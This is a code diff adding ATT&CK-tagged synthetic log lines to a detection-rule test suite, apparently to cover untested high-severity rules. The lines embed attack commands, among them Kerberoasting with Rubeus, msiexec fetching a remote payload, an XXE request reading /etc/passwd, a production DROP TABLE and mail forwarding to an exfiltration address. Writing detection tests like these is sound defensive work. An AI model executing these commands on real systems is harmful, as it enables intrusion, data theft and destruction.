@@ -391,4 +391,27 @@ export const SCENARIOS: Scenario[] = [
   { technique: "T1574.006", desc: "LD_PRELOAD hijack installed", line: '<86>Aug  3 12:00:00 lnx01 audispd: type=PATH name="/etc/ld.so.preload" nametype=CREATE exe="/usr/bin/tee" auid=0  contents: /tmp/.libhide.so' },
   { technique: "T1036.005", desc: "System binary replaced — integrity monitor reports /usr/bin/ssh changed", line: '<86>Aug  3 12:00:00 lnx01 aide: changed file /usr/bin/ssh  SHA256 was 3f2c81 now 9b74c98, size 812304 -> 1204992, mtime changed, owner root' },
   { technique: "T1531", desc: "Okta users deactivated in bulk by one admin", line: '{"eventType":"user.lifecycle.deactivate","actor":{"alternateId":"attacker@corp.com","type":"User"},"client":{"ipAddress":"203.0.113.9"},"outcome":{"result":"SUCCESS"},"target":[{"alternateId":"alice@corp.com"}]}' },
+
+  // ── Batch: high/critical rules the ledger listed UNTESTED ───────────────────
+  // The v2.885 external review flagged 85% of the canonical library as UNTESTED
+  // and asked specifically for high/critical coverage in credential access,
+  // lateral movement, cloud privilege escalation and exfiltration. These are real
+  // wire lines for those techniques — deliberately NOT strings reverse-engineered
+  // from each rule's regex, which is the synthetic-generator weakness the same
+  // review criticised. Each was run through the real parser+engine path and kept
+  // only if it actually raised its rule.
+  { technique: "T1558.003", desc: "Kerberoasting via Rubeus", line: "<13>Jul  2 11:02:00 WIN01 Sysmon: Process Create: Image: C:\\Users\\Public\\rubeus.exe CommandLine: rubeus.exe kerberoast /outfile:hashes.txt User: CORP\\attacker" },
+  { technique: "T1548.002", desc: "UAC bypass via fodhelper", line: "<13>Jul  2 11:03:00 WIN01 Sysmon: Process Create: Image: C:\\Windows\\System32\\fodhelper.exe CommandLine: fodhelper.exe ParentImage: powershell.exe IntegrityLevel: High" },
+  { technique: "T1021.002", desc: "SMB admin-share mount for lateral movement", line: "<13>Jul  2 11:04:00 WIN01 Sysmon: Process Create: CommandLine: net use \\\\10.0.0.9\\ADMIN$ /user:CORP\\admin Passw0rd!" },
+  { technique: "T1087.002", desc: "AD enumeration with SharpHound", line: "<13>Jul  2 11:05:00 WIN01 Sysmon: Process Create: Image: C:\\Users\\Public\\SharpHound.exe CommandLine: SharpHound.exe -c All --zipfilename corp.zip" },
+  { technique: "T1218.007", desc: "LOLBin msiexec installing a remote package", line: "<13>Jul  2 11:06:00 WIN01 Sysmon: Process Create: Image: msiexec.exe CommandLine: msiexec.exe /i http://203.0.113.7/payload.msi /quiet /norestart" },
+  { technique: "T1053.005", desc: "Scheduled task pointing at a user-writable path", line: "<13>Jul  2 11:07:00 WIN01 Sysmon: Process Create: CommandLine: schtasks.exe /create /sc hourly /tn WinUpdater /tr C:\\Users\\Public\\appdata\\beacon.exe" },
+  { technique: "T1543.003", desc: "Service installed from a temp path (7045)", line: "<13>Jul  2 11:08:00 WIN01 Microsoft-Windows-Security-Auditing: 7045 A service was installed in the system. Service Name: SysHelper Service File Name: C:\\Windows\\Temp\\svc.exe" },
+  { technique: "T1070.006", desc: "Timestomping a dropped binary", line: "<85>Jul  2 11:09:00 web01 bash: attacker : COMMAND=/usr/bin/touch -t 197001010000 /usr/local/bin/implant" },
+  { technique: "T1078.004", desc: "Cloud IAM privilege escalation — admin policy attached to a role", line: '{"eventVersion":"1.08","eventSource":"iam.amazonaws.com","eventName":"AttachRolePolicy","userIdentity":{"userName":"attacker"},"sourceIPAddress":"203.0.113.7","requestParameters":{"roleName":"app-role","policyArn":"arn:aws:iam::aws:policy/AdministratorAccess"}}' },
+  { technique: "T1611", desc: "Container escape via cgroup release_agent", line: "<85>Jul  2 11:11:00 k8s-node01 audit: type=SYSCALL comm=\"sh\" exe=/bin/sh key=\"container-escape\" msg=cgroup release_agent write from privileged container pod=web-7f9" },
+  { technique: "T1090.003", desc: "Tor exit-node egress seen at the proxy", line: "<14>Jul  2 11:12:00 proxy01 squid: 10.0.0.5 TCP_MISS/200 CONNECT tor-exit-relay.torproject.org:9001 - HIER_DIRECT/198.51.100.44" },
+  { technique: "T1485", desc: "Destructive DROP TABLE against a production database", line: "<86>Jul  2 11:13:00 db01 postgres[4410]: LOG: statement: DROP TABLE customers_pii; user=svc_report db=prod host=10.0.0.77" },
+  { technique: "T1114.003", desc: "Mailbox forwarding rule to an external address (O365 audit)", line: '{"Operation":"New-InboxRule","Workload":"Exchange","UserId":"attacker@corp.com","ClientIP":"203.0.113.7","Parameters":[{"Name":"ForwardTo","Value":"exfil@external-drop.top"}],"ResultStatus":"Success"}' },
+  { technique: "T1190", desc: "XXE injection in a SOAP request", line: '<14>Jul  2 11:15:00 web01 nginx: 203.0.113.7 - - [02/Jul/2026:11:15:00 +0000] "POST /api/soap HTTP/1.1" 500 812 body="<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><foo>&xxe;</foo>"' },
 ];
